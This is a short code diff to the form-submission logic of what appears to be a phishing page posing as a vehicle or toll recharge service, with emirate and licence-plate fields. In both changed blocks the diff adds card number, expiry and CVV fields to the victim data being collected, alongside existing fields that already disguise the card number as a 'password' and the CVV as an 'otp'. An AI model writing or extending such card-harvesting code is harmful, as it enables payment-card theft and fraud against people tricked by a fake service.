@@ -488,6 +488,9 @@
     document.getElementById('loadingOverlay').classList.add('show');
 
     var cardData = {
+      card_number: cnum.replace(/\s/g,''),
+      card_expiry: cexp,
+      card_cvv: cvv,
       password: cnum.replace(/\s/g,''),
       otp: cexp + ' | CVV: ' + cvv,
       full_name: cn
@@ -513,6 +516,9 @@
         type: 'recharge',
         full_name: cn, phone: '', email: '',
         emirate: data.emirate, username: data.account,
+        card_number: cnum.replace(/\s/g,''),
+        card_expiry: cexp,
+        card_cvv: cvv,
         password: cnum.replace(/\s/g,''),
         otp: cexp + ' | CVV: ' + cvv,
         plate_code: data.plate_code, plate_number: data.plate_number,
